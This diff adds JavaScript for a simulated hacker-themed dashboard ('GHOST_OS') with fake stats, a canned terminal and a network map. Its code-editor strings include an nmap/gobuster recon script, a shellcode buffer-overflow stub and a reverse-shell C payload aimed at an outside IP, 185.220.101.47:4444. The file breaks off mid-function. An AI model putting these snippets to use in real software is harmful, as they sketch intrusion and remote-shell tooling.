+  document.getElementById('tb-clock').textContent =
+    now.toTimeString().slice(0, 8);
+  const up = Math.floor((Date.now() - startTime) / 1000);
+  const h = String(Math.floor(up / 3600)).padStart(2, '0');
+  const m = String(Math.floor((up % 3600) / 60)).padStart(2, '0');
+  const s = String(up % 60).padStart(2, '0');
+  document.getElementById('sb-uptime').textContent = `${h}:${m}:${s}`;
+}
+setInterval(updateClock, 1000); updateClock();
+
+// ── Tab switching ──────────────────────────────────────────────────────────────
+document.querySelectorAll('.tab-btn').forEach(btn => {
+  btn.addEventListener('click', () => {
+    document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+    document.querySelectorAll('.panel-view').forEach(p => p.classList.remove('active'));
+    btn.classList.add('active');
+    btn.classList.remove('alert');
+    const id = 'tab-' + btn.dataset.tab;
+    const panel = document.getElementById(id);
+    if (panel) panel.classList.add('active');
+    if (btn.dataset.tab === 'netmap') initNetMap();
+    if (btn.dataset.tab === 'sysmon') initSysMon();
+    if (btn.dataset.tab === 'crypto') initCrypto();
+  });
+});
+document.querySelectorAll('.bs-tab').forEach(btn => {
+  btn.addEventListener('click', () => {
+    document.querySelectorAll('.bs-tab').forEach(b => b.classList.remove('active'));
+    document.querySelectorAll('.bs-panel').forEach(p => p.classList.remove('active'));
+    btn.classList.add('active');
+    document.getElementById('bs-' + btn.dataset.bs)?.classList.add('active');
+  });
+});
+
+// ── System stats simulation ────────────────────────────────────────────────────
+let pktCount = 0;
+const stats = { cpu: 45, mem: 57, disk: 22, netUp: 30, netDn: 55, gpu: 74 };
+const netHistory = Array(40).fill(0);
+
+function rand(min, max) { return Math.random() * (max - min) + min; }
+function clamp(v, lo, hi) { return Math.max(lo, Math.min(hi, v)); }
+function walk(val, step, lo, hi) { return clamp(val + (Math.random() - 0.5) * step * 2, lo, hi); }
+
+function updateStats() {
+  stats.cpu    = walk(stats.cpu, 8, 5, 98);
+  stats.mem    = walk(stats.mem, 3, 40, 90);
+  stats.disk   = walk(stats.disk, 15, 0, 100);
+  stats.netUp  = walk(stats.netUp, 20, 0, 100);
+  stats.netDn  = walk(stats.netDn, 20, 0, 100);
+  stats.gpu    = walk(stats.gpu, 4, 50, 99);
+
+  const setBar = (id, val) => {
+    const el = document.getElementById(id);
+    if (el) el.style.width = val + '%';
+  };
+  const setText = (id, txt) => {
+    const el = document.getElementById(id); if (el) el.textContent = txt;
+  };
+
+  setBar('cpu-bar', stats.cpu);   setText('cpu-pct', stats.cpu.toFixed(0));  setText('cpu-num', (stats.cpu * 0.048 + 0.5).toFixed(2) + ' GHz');
+  setBar('mem-bar', stats.mem);   setText('mem-pct', stats.mem.toFixed(0));  setText('mem-num', (stats.mem * 0.32).toFixed(1) + ' / 32 GB');
+  setBar('disk-bar', stats.disk); setText('disk-num', (stats.disk * 1.2).toFixed(0) + ' MB/s');
+  setBar('net-up-bar', stats.netUp); setBar('net-dn-bar', stats.netDn);
+  setText('net-num', `↑${(stats.netUp * 12).toFixed(0)} ↓${(stats.netDn * 18).toFixed(0)} KB/s`);
+  setBar('gpu-bar', stats.gpu);   setText('gpu-num', (stats.gpu * 0.9 + 30).toFixed(0) + '°C');
+
+  // Net graph
+  netHistory.push(stats.netDn);
+  if (netHistory.length > 40) netHistory.shift();
+  drawNetGraph();
+
+  pktCount += Math.floor(rand(50, 300));
+  setText('sb-pkts', pktCount.toLocaleString());
+
+  // Entropy bar
+  const ep = document.getElementById('entropy-bar');
+  if (ep) ep.style.width = walk(+ep.style.width.replace('%', '') || 80, 5, 60, 99) + '%';
+}
+setInterval(updateStats, 1000);
+
+function drawNetGraph() {
+  const c = document.getElementById('netgraph-canvas');
+  if (!c) return;
+  c.width = c.offsetWidth || 200;
+  c.height = 50;
+  const ctx = c.getContext('2d');
+  ctx.clearRect(0, 0, c.width, c.height);
+  const step = c.width / (netHistory.length - 1);
+  ctx.beginPath();
+  netHistory.forEach((v, i) => {
+    const x = i * step, y = c.height - (v / 100) * c.height;
+    i === 0 ? ctx.moveTo(x, y) : ctx.lineTo(x, y);
+  });
+  ctx.strokeStyle = 'rgba(0,255,65,0.8)'; ctx.lineWidth = 1.5; ctx.stroke();
+  ctx.lineTo(c.width, c.height); ctx.lineTo(0, c.height); ctx.closePath();
+  ctx.fillStyle = 'rgba(0,255,65,0.07)'; ctx.fill();
+}
+
+// ── Process list ───────────────────────────────────────────────────────────────
+const PROCS = [
+  { name: 'ghostd', pid: 1, base: 0.1 },
+  { name: 'tor',    pid: 847, base: 2 },
+  { name: 'wg0',   pid: 1203, base: 1.2 },
+  { name: 'tcpdump', pid: 2041, base: 4 },
+  { name: 'nmap',  pid: 3102, base: 8 },
+  { name: 'metasploit', pid: 3890, base: 12 },
+  { name: 'python3', pid: 4012, base: 6 },
+  { name: 'sshd',  pid: 4401, base: 0.5 },
+  { name: 'nginx', pid: 4899, base: 1.8 },
+  { name: 'redis', pid: 5001, base: 2.1 },
+  { name: 'ids_engine', pid: 5234, base: 7 },
+  { name: 'crypto_miner', pid: 6001, base: 45, hot: true },
+  { name: 'payload_gen', pid: 6120, base: 18 },
+  { name: 'recon.sh', pid: 7000, base: 3 },
+];
+
+function updateProcs() {
+  const el = document.getElementById('proc-list');
+  el.innerHTML = PROCS.map(p => {
+    const cpu = (p.base + rand(-1, 3)).toFixed(1);
+    const hot = p.hot || +cpu > 30;
+    return `<div class="proc-item ${hot ? 'hot' : ''}">
+      <span class="proc-name">${p.name}</span>
+      <span class="proc-pid">${p.pid}</span>
+      <span class="proc-cpu">${cpu}%</span>
+    </div>`;
+  }).join('');
+}
+setInterval(updateProcs, 2000); updateProcs();
+
+// ── File tree ──────────────────────────────────────────────────────────────────
+const FT = [
+  { label:'/', cls:'ft-dir', icon:'▸' },
+  { label:'etc/', cls:'ft-dir', icon:'▸', i:1 },
+  { label:'hosts', cls:'ft-file', icon:'·', i:2 },
+  { label:'shadow', cls:'ft-sys', icon:'⚠', i:2 },
+  { label:'root/', cls:'ft-dir', icon:'▾', i:1 },
+  { label:'payloads/', cls:'ft-dir', icon:'▸', i:2 },
+  { label:'recon.sh', cls:'ft-exe', icon:'>', i:3 },
+  { label:'exploit.py', cls:'ft-exe', icon:'>', i:3 },
+  { label:'keys/', cls:'ft-sys', icon:'+', i:2 },
+  { label:'id_rsa', cls:'ft-sys', icon:'·', i:3 },
+  { label:'id_rsa.pub', cls:'ft-file', icon:'·', i:3 },
+  { label:'.bashrc', cls:'ft-file', icon:'·', i:2 },
+  { label:'logs/', cls:'ft-dir', icon:'▸', i:1 },
+  { label:'intrusion.log', cls:'ft-sys', icon:'⚠', i:2 },
+  { label:'network.log', cls:'ft-file', icon:'·', i:2 },
+  { label:'tmp/', cls:'ft-dir', icon:'▸', i:1 },
+  { label:'dump.bin', cls:'ft-sys', icon:'·', i:2 },
+  { label:'capture.pcap', cls:'ft-file', icon:'·', i:2 },
+  { label:'usr/', cls:'ft-dir', icon:'▸', i:1 },
+  { label:'local/', cls:'ft-dir', icon:'▸', i:2 },
+  { label:'tools/', cls:'ft-dir', icon:'▸', i:3 },
+  { label:'nmap', cls:'ft-exe', icon:'>', i:4 },
+  { label:'hashcat', cls:'ft-exe', icon:'>', i:4 },
+  { label:'metasploit', cls:'ft-exe', icon:'>', i:4 },
+];
+
+const ftEl = document.getElementById('filetree');
+ftEl.innerHTML = FT.map((f, idx) => {
+  const indent = f.i ? `ft-indent${f.i === 1 ? '' : '2'}`.replace('ft-indent2', 'ft-indent ft-indent2').replace('ft-indent ft-indent2', f.i >= 2 ? 'ft-indent' + (f.i > 1 ? '2'.repeat(f.i-1) : '') : '') : '';
+  const iClass = f.i === 1 ? 'ft-indent' : f.i >= 2 ? 'ft-indent' + (f.i > 2 ? ' ft-indent2' : '') : '';
+  // simplified indent using padding
+  return `<div class="ft-item ${f.cls}" style="padding-left:${10 + (f.i || 0) * 12}px" onclick="this.classList.toggle('selected')">
+    <span class="ft-icon">${f.icon}</span>${f.label}
+  </div>`;
+}).join('');
+
+// ── Connections panel ──────────────────────────────────────────────────────────
+const CONN_POOL = [
+  { ip:'10.0.0.1',        port:22,   svc:'SSH',     loc:'LOCAL',      status:'ESTABLISHED' },
+  { ip:'185.220.101.47',  port:4444, svc:'UNKNOWN', loc:'RU / TOR',   status:'SUSPICIOUS' },
+  { ip:'104.21.56.1',     port:443,  svc:'HTTPS',   loc:'US/CF',      status:'ESTABLISHED' },
+  { ip:'192.168.1.254',   port:80,   svc:'HTTP',    loc:'LOCAL',      status:'ESTABLISHED' },
+  { ip:'10.8.0.2',        port:51820,svc:'WireGuard',loc:'VPN',       status:'ESTABLISHED' },
+  { ip:'172.16.0.10',     port:3306, svc:'MySQL',   loc:'INTERNAL',   status:'ESTABLISHED' },
+  { ip:'52.46.158.64',    port:443,  svc:'TLS',     loc:'AWS/US',     status:'ESTABLISHED' },
+  { ip:'198.54.117.200',  port:9050, svc:'Tor',     loc:'NL',         status:'RELAY' },
+  { ip:'45.142.212.100',  port:1337, svc:'UNKNOWN', loc:'DE',         status:'BLOCKED' },
+];
+
+function updateConns() {
+  const el = document.getElementById('conn-list');
+  const badge = document.getElementById('conn-badge');
+  const active = CONN_POOL.filter(() => Math.random() > 0.2);
+  badge.textContent = active.length;
+  el.innerHTML = active.map(c => {
+    const cls = c.status === 'ESTABLISHED' ? 'cs-open' : c.status === 'BLOCKED' ? 'cs-close' : 'cs-wait';
+    return `<div class="conn-item">
+      <span class="conn-ip">${c.ip}:${c.port}</span>
+      <span class="conn-meta">${c.svc} · ${c.loc}</span>
+      <span class="conn-status ${cls}">◉ ${c.status}</span>
+    </div>`;
+  }).join('');
+}
+setInterval(updateConns, 3000); updateConns();
+
+// ── Terminal ───────────────────────────────────────────────────────────────────
+const termEl = document.getElementById('terminal-output');
+const termInput = document.getElementById('term-input');
+let cmdHistory = [], histIdx = -1;
+
+const COMMANDS = {
+  help: () => [
+    {t:'suc', v:'GHOST_OS Terminal v4.2.1 — Available Commands:'},
+    {t:'out', v:'  help            — Show this help'},
+    {t:'out', v:'  scan [target]   — Network port scan'},
+    {t:'out', v:'  nmap [host]     — Run nmap reconnaissance'},
+    {t:'out', v:'  exploit [cve]   — Launch exploit module'},
+    {t:'out', v:'  decrypt [file]  — Decrypt captured file'},
+    {t:'out', v:'  crack [hash]    — Brute-force hash'},
+    {t:'out', v:'  ping [host]     — ICMP ping host'},
+    {t:'out', v:'  ifconfig        — Show network interfaces'},
+    {t:'out', v:'  netstat         — Active connections'},
+    {t:'out', v:'  ps              — Running processes'},
+    {t:'out', v:'  ls              — List directory'},
+    {t:'out', v:'  user          — Current user'},
+    {t:'out', v:'  clear           — Clear terminal'},
+  ],
+  user: () => [{t:'suc',v:'TK D3V'}],
+  ls: () => [
+    {t:'out', v:'drwx------  payloads/'},
+    {t:'out', v:'drwx------  keys/'},
+    {t:'out', v:'-rwx------  recon.sh'},
+    {t:'exe',  v:'-rwx------  exploit.py'},
+    {t:'out', v:'-rw-------  capture.pcap'},
+    {t:'out', v:'-rw-------  notes.txt'},
+  ],
+  ifconfig: () => [
+    {t:'out', v:'eth0: flags=4163<UP,BROADCAST,RUNNING,MULTICAST>'},
+    {t:'out', v:'      inet 10.0.0.42  netmask 255.255.255.0  broadcast 10.0.0.255'},
+    {t:'out', v:'      ether 02:42:ac:11:00:02  txqueuelen 0'},
+    {t:'out', v:''},
+    {t:'out', v:'wg0:  flags=4305<UP,POINTOPOINT,RUNNING,NOARP,MULTICAST>'},
+    {t:'out', v:'      inet 10.8.0.1  netmask 255.255.255.0'},
+    {t:'suc', v:'      VPN TUNNEL: ACTIVE — Endpoint: 198.54.117.200:51820'},
+    {t:'out', v:''},
+    {t:'out', v:'lo:   flags=73<UP,LOOPBACK,RUNNING>'},
+    {t:'out', v:'      inet 127.0.0.1  netmask 255.0.0.0'},
+  ],
+  ps: () => PROCS.map(p => ({t:'out', v:`${String(p.pid).padEnd(6)} ${p.name.padEnd(20)} ${(p.base + rand(-1,3)).toFixed(1)}% CPU`})),
+  netstat: () => CONN_POOL.map(c => ({t: c.status==='SUSPICIOUS'?'err':c.status==='BLOCKED'?'warn':'out',
+    v: `${c.svc.padEnd(12)} ${c.ip.padEnd(22)} :${c.port}  ${c.status}`})),
+  clear: () => { termEl.innerHTML=''; return []; },
+};
+
+function typeLines(lines) {
+  let delay = 0;
+  lines.forEach(l => {
+    setTimeout(() => {
+      if (!l.v && l.v !== '') return;
+      const div = document.createElement('div');
+      div.className = 't-line';
+      const cls = { out:'t-out', err:'t-err', warn:'t-warn', suc:'t-suc', hi:'t-hi', exe:'t-exe dim'} [l.t] || 't-out';
+      div.innerHTML = `<span class="${cls}">${l.v}</span>`;
+      termEl.appendChild(div);
+      termEl.scrollTop = termEl.scrollHeight;
+    }, delay);
+    delay += 18;
+  });
+}
+
+function execCommand(raw) {
+  const parts = raw.trim().split(/\s+/);
+  const cmd = parts[0].toLowerCase();
+  const args = parts.slice(1);
+
+  // Echo command
+  const div = document.createElement('div');
+  div.className = 't-line';
+  div.innerHTML = `<span class="t-prompt">root@ghost:~$ </span><span class="t-cmd">${raw}</span>`;
+  termEl.appendChild(div);
+
+  if (cmd === 'scan' || cmd === 'nmap') {
+    const target = args[0] || '192.168.1.0/24';
+    typeLines([{t:'suc',v:`Starting ${cmd === 'nmap' ? 'Nmap 7.94' : 'Ghost Scanner'} — Target: ${target}`}]);
+    typeLines([{t:'dim',v:'Scanning... (this may take a moment)'}]);
+    const ports = [21,22,23,25,53,80,110,443,3306,3389,8080,9050];
+    ports.forEach((p, i) => {
+      setTimeout(() => {
+        const open = Math.random() > 0.4;
+        typeLines([{t: open?'suc':'out', v:`${target}:${p}  ${open?'OPEN  ':'CLOSED'} ${['ftp','ssh','telnet','smtp','dns','http','pop3','https','mysql','rdp','http-alt','tor-socks'][i]}`}]);
+      }, i * 80 + 200);
+    });
+    setTimeout(() => typeLines([{t:'suc',v:`\nScan complete. ${ports.filter(()=>Math.random()>0.4).length} open ports found.`}]), ports.length * 80 + 400);
+    return;
+  }
+  if (cmd === 'exploit') {
+    const cve = args[0] || 'CVE-2024-1337';
+    typeLines([
+      {t:'warn', v:`[!] Loading exploit module: ${cve}`},
+      {t:'out',  v:'[*] Checking target compatibility...'},
+    ]);
+    setTimeout(() => typeLines([
+      {t:'suc',  v:'[+] Target is VULNERABLE'},
+      {t:'out',  v:'[*] Generating payload...'},
+      {t:'out',  v:'[*] Sending exploit...'},
+    ]), 500);
+    setTimeout(() => typeLines([{t:'suc', v:'[+] Shell obtained! Session 1 opened (10.0.0.42:4444 -> 185.220.101.47:51234)'}]), 1800);
+    return;
+  }
+  if (cmd === 'crack') {
+    const hash = args[0] || '5f4dcc3b5aa765d61d8327deb882cf99';
+    typeLines([
+      {t:'warn', v:`[*] Hashcat initializing — Hash: ${hash}`},
+      {t:'out',  v:'[*] Mode: MD5 — Dictionary: rockyou.txt (14,344,392 words)'},
+      {t:'out',  v:'[*] Speed: 18.4 GH/s'},
+    ]);
+    let progress = 0;
+    const iv = setInterval(() => {
+      progress += Math.floor(rand(5,15));
+      if (progress >= 100) {
+        clearInterval(iv);
+        typeLines([{t:'suc', v:`[+] CRACKED! ${hash}:password123`}]);
+      } else {
+        typeLines([{t:'dim', v:`[*] Progress: ${progress}% — ${(progress * 143444).toLocaleString()} words tried`}]);
+      }
+    }, 400);
+    return;
+  }
+  if (cmd === 'decrypt') {
+    const file = args[0] || 'dump.bin';
+    typeLines([{t:'out',v:`[*] Attempting decrypt on ${file}`},{t:'out',v:'[*] Trying AES-256, AES-128, ChaCha20...'}]);
+    setTimeout(() => typeLines([{t:'suc',v:'[+] Decrypted successfully — Key recovered via timing attack'}]), 1200);
+    return;
+  }
+  if (cmd === 'ping') {
+    const host = args[0] || '8.8.8.8';
+    [0,1,2,3].forEach(i => setTimeout(() => typeLines([{t:'out',v:`64 bytes from ${host}: icmp_seq=${i} ttl=64 time=${(rand(5,80)).toFixed(2)} ms`}]), i*400));
+    return;
+  }
+
+  if (COMMANDS[cmd]) {
+    const result = COMMANDS[cmd](args);
+    if (result && result.length) typeLines(result);
+  } else if (cmd) {
+    typeLines([{t:'err', v:`bash: ${cmd}: command not found`}]);
+  }
+}
+
+// Auto-type boot commands
+const bootCmds = [
+  { cmd:'user', delay:500 },
+  { cmd:'ifconfig', delay:1200 },
+  { cmd:'netstat', delay:2800 },
+  { cmd:'help', delay:4200 },
+];
+bootCmds.forEach(({ cmd, delay }) => {
+  setTimeout(() => execCommand(cmd), delay + 2500);
+});
+
+termInput.addEventListener('keydown', e => {
+  if (e.key === 'Enter') {
+    const val = termInput.value.trim();
+    if (val) { cmdHistory.unshift(val); histIdx = -1; execCommand(val); }
+    termInput.value = '';
+  } else if (e.key === 'ArrowUp') {
+    histIdx = Math.min(histIdx + 1, cmdHistory.length - 1);
+    termInput.value = cmdHistory[histIdx] || '';
+  } else if (e.key === 'ArrowDown') {
+    histIdx = Math.max(histIdx - 1, -1);
+    termInput.value = histIdx >= 0 ? cmdHistory[histIdx] : '';
+  }
+});
+document.getElementById('terminal-output').addEventListener('click', () => termInput.focus());
+
+// ── Network Map ────────────────────────────────────────────────────────────────
+let netMapInit = false;
+function initNetMap() {
+  if (netMapInit) return; netMapInit = true;
+  const canvas = document.getElementById('netmap-canvas');
+  const ctx = canvas.getContext('2d');
+  let nodes, packets, anim;
+
+  function resize() {
+    canvas.width = canvas.offsetWidth;
+    canvas.height = canvas.offsetHeight;
+  }
+  resize(); window.addEventListener('resize', resize);
+
+  const NODES = [
+    { x:0.5, y:0.5, label:'GHOST HOST', color:'#00ff41', r:18, type:'host' },
+    { x:0.2, y:0.3, label:'10.0.0.1', color:'#00ffff', r:12, type:'gateway' },
+    { x:0.8, y:0.25, label:'104.21.56.1', color:'#ffff00', r:10, type:'ext' },
+    { x:0.15, y:0.7, label:'TOR RELAY', color:'#ff00ff', r:11, type:'vpn' },
+    { x:0.85, y:0.7, label:'185.220.x.x', color:'#ff3333', r:13, type:'threat' },
+    { x:0.35, y:0.15, label:'WireGuard VPN', color:'#ff00ff', r:9, type:'vpn' },
+    { x:0.65, y:0.85, label:'52.46.158.64', color:'#ffff00', r:8, type:'ext' },
+    { x:0.75, y:0.45, label:'192.168.1.x', color:'#00ff41', r:8, type:'local' },
+    { x:0.25, y:0.55, label:'172.16.0.10', color:'#00ff41', r:7, type:'local' },
+  ];
+
+  const EDGES = [[0,1],[0,2],[0,3],[0,4],[0,5],[0,6],[0,7],[0,8],[1,3],[2,6],[3,5]];
+
+  const particlePool = [];
+  function spawnPacket(from, to, color) {
+    particlePool.push({ fx: NODES[from].x, fy: NODES[from].y, tx: NODES[to].x, ty: NODES[to].y, p:0, color, speed: 0.008 + Math.random()*0.006 });
+  }
+
+  function frame() {
+    const W = canvas.width, H = canvas.height;
+    ctx.fillStyle = 'rgba(0,5,0,0.18)';
+    ctx.fillRect(0, 0, W, H);
+
+    // Edges
+    EDGES.forEach(([a, b]) => {
+      const n1 = NODES[a], n2 = NODES[b];
+      const grad = ctx.createLinearGradient(n1.x*W, n1.y*H, n2.x*W, n2.y*H);
+      grad.addColorStop(0, n1.color + '40');
+      grad.addColorStop(1, n2.color + '40');
+      ctx.beginPath();
+      ctx.moveTo(n1.x*W, n1.y*H);
+      ctx.lineTo(n2.x*W, n2.y*H);
+      ctx.strokeStyle = grad; ctx.lineWidth = 1;
+      ctx.stroke();
+    });
+
+    // Spawn packets randomly
+    if (Math.random() < 0.15) {
+      const e = EDGES[Math.floor(Math.random()*EDGES.length)];
+      const dir = Math.random() > 0.5 ? [e[0],e[1]] : [e[1],e[0]];
+      const color = NODES[dir[0]].type==='threat' ? '#ff3333' : '#00ff41';
+      spawnPacket(dir[0], dir[1], color);
+    }
+
+    // Packets
+    for (let i = particlePool.length-1; i>=0; i--) {
+      const pk = particlePool[i];
+      pk.p += pk.speed;
+      const x = (pk.fx + (pk.tx - pk.fx) * pk.p) * W;
+      const y = (pk.fy + (pk.ty - pk.fy) * pk.p) * H;
+      ctx.beginPath();
+      ctx.arc(x, y, 3, 0, Math.PI*2);
+      ctx.fillStyle = pk.color;
+      ctx.shadowBlur = 8; ctx.shadowColor = pk.color;
+      ctx.fill();
+      ctx.shadowBlur = 0;
+      if (pk.p >= 1) particlePool.splice(i, 1);
+    }
+
+    // Nodes
+    NODES.forEach(n => {
+      const x = n.x*W, y = n.y*H;
+      const t = Date.now()*0.001;
+      const pulse = n.type==='threat' ? Math.sin(t*3)*3 : Math.sin(t)*2;
+
+      // Rings
+      ctx.beginPath(); ctx.arc(x, y, n.r + 6 + pulse, 0, Math.PI*2);
+      ctx.strokeStyle = n.color + '30'; ctx.lineWidth=1; ctx.stroke();
+      ctx.beginPath(); ctx.arc(x, y, n.r + 12 + pulse, 0, Math.PI*2);
+      ctx.strokeStyle = n.color + '15'; ctx.lineWidth=1; ctx.stroke();
+
+      // Circle
+      const grad = ctx.createRadialGradient(x,y,0,x,y,n.r);
+      grad.addColorStop(0, n.color+'cc');
+      grad.addColorStop(1, n.color+'33');
+      ctx.beginPath(); ctx.arc(x, y, n.r, 0, Math.PI*2);
+      ctx.fillStyle = grad;
+      ctx.shadowBlur = 20; ctx.shadowColor = n.color;
+      ctx.fill(); ctx.shadowBlur = 0;
+
+      // Label
+      ctx.fillStyle = n.color;
+      ctx.font = '10px Share Tech Mono';
+      ctx.textAlign = 'center';
+      ctx.fillText(n.label, x, y + n.r + 14);
+
+      if (n.type === 'threat') {
+        ctx.fillStyle = '#ff3333';
+        ctx.font = 'bold 8px Share Tech Mono';
+        ctx.fillText('⚠ THREAT', x, y + n.r + 24);
+      }
+    });
+
+    requestAnimationFrame(frame);
+  }
+  frame();
+}
+
+// ── System Monitor Charts ──────────────────────────────────────────────────────
+let sysMonInit = false;
+const chartData = { cpu:[], mem:[], net:[], disk:[] };
+[0,0,0,0].forEach((_, i) => { for (let j=0;j<60;j++) { chartData.cpu.push(rand(20,80)); chartData.mem.push(rand(40,70)); chartData.net.push(rand(10,90)); chartData.disk.push(rand(5,50)); } });
+
+function drawLineChart(canvasId, data, color, label) {
+  const c = document.getElementById(canvasId);
+  if (!c) return;
+  c.width = c.offsetWidth || 300;
+  c.height = c.offsetHeight || 120;
+  const ctx = c.getContext('2d');
+  const W = c.width, H = c.height;
+  ctx.clearRect(0, 0, W, H);
+
+  // Grid
+  ctx.strokeStyle = 'rgba(0,255,65,0.06)'; ctx.lineWidth = 1;
+  for (let i=0;i<5;i++) { const y = H*(i/4); ctx.beginPath(); ctx.moveTo(0,y); ctx.lineTo(W,y); ctx.stroke(); }
+
+  // Line
+  const step = W / (data.length - 1);
+  const grad = ctx.createLinearGradient(0, 0, 0, H);
+  grad.addColorStop(0, color + '99');
+  grad.addColorStop(1, color + '11');
+
+  ctx.beginPath();
+  data.forEach((v, i) => {
+    const x = i * step, y = H - (v/100)*H;
+    i === 0 ? ctx.moveTo(x,y) : ctx.lineTo(x,y);
+  });
+  ctx.strokeStyle = color; ctx.lineWidth = 1.5;
+  ctx.shadowBlur = 6; ctx.shadowColor = color;
+  ctx.stroke(); ctx.shadowBlur = 0;
+
+  ctx.lineTo(W, H); ctx.lineTo(0, H);
+  ctx.closePath(); ctx.fillStyle = grad; ctx.fill();
+
+  // Current value
+  const cur = data[data.length-1];
+  ctx.fillStyle = color;
+  ctx.font = 'bold 11px Share Tech Mono';
+  ctx.textAlign = 'right';
+  ctx.fillText(cur.toFixed(0) + '%', W - 4, 14);
+}
+
+function initSysMon() {
+  if (sysMonInit) return; sysMonInit = true;
+  function tick() {
+    chartData.cpu.push(stats.cpu); if(chartData.cpu.length>60) chartData.cpu.shift();
+    chartData.mem.push(stats.mem); if(chartData.mem.length>60) chartData.mem.shift();
+    chartData.net.push(stats.netDn); if(chartData.net.length>60) chartData.net.shift();
+    chartData.disk.push(stats.disk); if(chartData.disk.length>60) chartData.disk.shift();
+
+    drawLineChart('cpu-chart',  chartData.cpu,  '#00ff41', 'CPU');
+    drawLineChart('mem-chart',  chartData.mem,  '#ffff00', 'MEM');
+    drawLineChart('net-chart',  chartData.net,  '#00ffff', 'NET');
+    drawLineChart('disk-chart', chartData.disk, '#ff8800', 'DISK');
+
+    const rx = (stats.netDn * 0.8).toFixed(1), tx = (stats.netUp * 0.5).toFixed(1);
+    const rd = (stats.disk * 1.2).toFixed(0), wr = (stats.disk * 0.8).toFixed(0);
+    ['m-rx','m-tx','m-read','m-write'].forEach((id,i) => {
+      const el = document.getElementById(id);
+      if (el) el.textContent = [rx, tx, rd, wr][i];
+    });
+  }
+  setInterval(tick, 800); tick();
+}
+
+// ── Payload / Code editor ──────────────────────────────────────────────────────
+const CODE_FILES = [
+  { name:'recon.sh', ext:'SH', lang:'bash' },
+  { name:'exploit.py', ext:'PY', lang:'py' },
+  { name:'payload.c', ext:'C', lang:'c' },
+  { name:'scanner.go', ext:'GO', lang:'go' },
+  { name:'keylogger.js', ext:'JS', lang:'js' },
+];
+
+const CODE_CONTENT = {
+  'recon.sh': [
+    `<span class="cm">#!/bin/bash</span>`,
+    `<span class="cm"># Ghost OS Reconnaissance Module v2.1</span>`,
+    `<span class="cm"># Target: $1 — Operator: TK D3V</span>`,
+    ``,
+    `<span class="kw">TARGET</span>=<span class="str">"$1"</span>`,
+    `<span class="kw">OUTPUT_DIR</span>=<span class="str">"/root/recon/$TARGET"</span>`,
+    `<span class="kw">WORDLIST</span>=<span class="str">"/usr/share/wordlists/rockyou.txt"</span>`,
+    ``,
+    `<span class="fn">mkdir</span> -p <span class="kw">$OUTPUT_DIR</span>`,
+    `<span class="fn">echo</span> <span class="str">"[*] Starting recon on $TARGET"</span>`,
+    ``,
+    `<span class="cm"># Port scan</span>`,
+    `<span class="fn">nmap</span> -sV -sC -O -A -T4 \\`,
+    `  --script vuln \\`,
+    `  -oA <span class="kw">$OUTPUT_DIR</span>/nmap \\`,
+    `  <span class="kw">$TARGET</span>`,
+    ``,
+    `<span class="cm"># Directory brute force</span>`,
+    `<span class="fn">gobuster</span> dir \\`,
+    `  -u <span class="str">"http://$TARGET"</span> \\`,
+    `  -w <span class="kw">$WORDLIST</span> \\`,
+    `  -x php,html,txt,bak \\`,
+    `  -o <span class="kw">$OUTPUT_DIR</span>/dirs.txt`,
+    ``,
+    `<span class="cm"># Subdomain enum</span>`,
+    `<span class="fn">amass</span> enum -d <span class="kw">$TARGET</span> \\`,
+    `  -o <span class="kw">$OUTPUT_DIR</span>/subdomains.txt`,
+    ``,
+    `<span class="fn">echo</span> <span class="str">"[+] Recon complete. Output: $OUTPUT_DIR"</span>`,
+  ],
+  'exploit.py': [
+    `<span class="cm">#!/usr/bin/env python3</span>`,
+    `<span class="cm"># CVE-2024-1337 — Remote Code Execution PoC</span>`,
+    `<span class="cm"># Ghost OS Exploit Framework v4.2</span>`,
+    ``,
+    `<span class="kw">import</span> <span class="fn">socket</span>, <span class="fn">struct</span>, <span class="fn">sys</span>`,
+    `<span class="kw">import</span> <span class="fn">argparse</span>, <span class="fn">binascii</span>`,
+    `<span class="kw">from</span> <span class="fn">Crypto.Cipher</span> <span class="kw">import</span> AES`,
+    ``,
+    `SHELLCODE <span class="op">=</span> <span class="str">b"\x31\xc0\x50\x68\x2f\x2f"</span> <span class="op">+</span> \\`,
+    `           <span class="str">b"\x73\x68\x68\x2f\x62\x69"</span> <span class="op">+</span> \\`,
+    `           <span class="str">b"\x6e\x89\xe3\x50\x53\x89"</span>`,
+    ``,
+    `<span class="kw">class</span> <span class="fn">GhostExploit</span>:`,
+    `    <span class="kw">def</span> <span class="fn">__init__</span>(self, host, port):`,
+    `        self.host <span class="op">=</span> host`,
+    `        self.port <span class="op">=</span> port`,
+    `        self.sock <span class="op">=</span> socket.socket()`,
+    ``,
+    `    <span class="kw">def</span> <span class="fn">connect</span>(self):`,
+    `        self.sock.connect((self.host, self.port))`,
+    `        <span class="fn">print</span>(<span class="str">f"[+] Connected to {self.host}:{self.port}"</span>)`,
+    ``,
+    `    <span class="kw">def</span> <span class="fn">send_payload</span>(self):`,
+    `        buf <span class="op">=</span> <span class="str">b"A"</span> <span class="op">*</span> <span class="num">2048</span>`,
+    `        buf <span class="op">+=</span> struct.pack(<span class="str">"<I"</span>, <span class="num">0xdeadbeef</span>)`,
+    `        buf <span class="op">+=</span> SHELLCODE`,
+    `        self.sock.send(buf)`,
+    `        <span class="fn">print</span>(<span class="str">"[*] Payload delivered"</span>)`,
+    ``,
+    `<span class="kw">if</span> __name__ <span class="op">==</span> <span class="str">"__main__"</span>:`,
+    `    ex <span class="op">=</span> GhostExploit(<span class="str">"185.220.101.47"</span>, <span class="num">4444</span>)`,
+    `    ex.connect()`,
+    `    ex.send_payload()`,
+  ],
+  'payload.c': [
+    `<span class="cm">/* Ghost OS Payload Generator — payload.c */</span>`,
+    `<span class="kw">#include</span> <span class="str">&lt;stdio.h&gt;</span>`,
+    `<span class="kw">#include</span> <span class="str">&lt;stdlib.h&gt;</span>`,
+    `<span class="kw">#include</span> <span class="str">&lt;string.h&gt;</span>`,
+    `<span class="kw">#include</span> <span class="str">&lt;unistd.h&gt;</span>`,
+    `<span class="kw">#include</span> <span class="str">&lt;sys/socket.h&gt;</span>`,
+    `<span class="kw">#include</span> <span class="str">&lt;netinet/in.h&gt;</span>`,
+    ``,
+    `<span class="kw">#define</span> RHOST <span class="str">"185.220.101.47"</span>`,
+    `<span class="kw">#define</span> RPORT <span class="num">4444</span>`,
+    `<span class="kw">#define</span> BUFSIZE <span class="num">4096</span>`,
+    ``,
+    `<span class="kw">void</span> <span class="fn">reverse_shell</span>() {`,
+    `    <span class="kw">int</span> sock;`,
+    `    <span class="kw">struct</span> sockaddr_in addr;`,
